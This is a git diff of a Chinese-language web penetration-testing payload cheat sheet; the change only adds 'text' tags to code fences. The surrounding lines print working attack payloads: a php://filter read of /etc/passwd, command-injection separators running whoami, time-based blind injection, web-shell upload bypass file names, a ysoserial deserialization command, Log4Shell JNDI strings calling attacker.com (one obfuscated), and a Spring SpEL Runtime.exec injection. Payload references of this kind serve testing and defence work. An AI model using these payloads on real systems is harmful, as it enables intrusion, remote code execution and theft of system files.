@@ -23,7 +23,7 @@ php://filter/|string.tags|system/etc/passwd
 
 ## 3. 命令注入
 
-```
+```text
 ; whoami
 | whoami
 & whoami
@@ -37,14 +37,14 @@ $(whoami)
 
 ### Linux
 
-```
+```text
 sleep 5
 ping -c 5 127.0.0.1
 ```
 
 ### Windows
 
-```
+```text
 timeout /t 5
 ping -n 5 127.0.0.1
 ```
@@ -83,7 +83,7 @@ java -jar ysoserial.jar GadgetChain1 "command"
 
 ### 双扩展名绕过
 
-```
+```text
 shell.php.jpg
 shell.php5
 shell.phtml
@@ -113,13 +113,13 @@ copy 1.jpg /b + shell.php /b shell.jpg
 
 ### Log4j (CVE-2021-44228)
 
-```
+```text
 ${jndi:ldap://attacker.com/a}
 ${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://attacker.com/a}
 ```
 
 ### Spring SpEL
 
-```
+```text
 ${T(java.lang.Runtime).getRuntime().exec('id')}
 ```
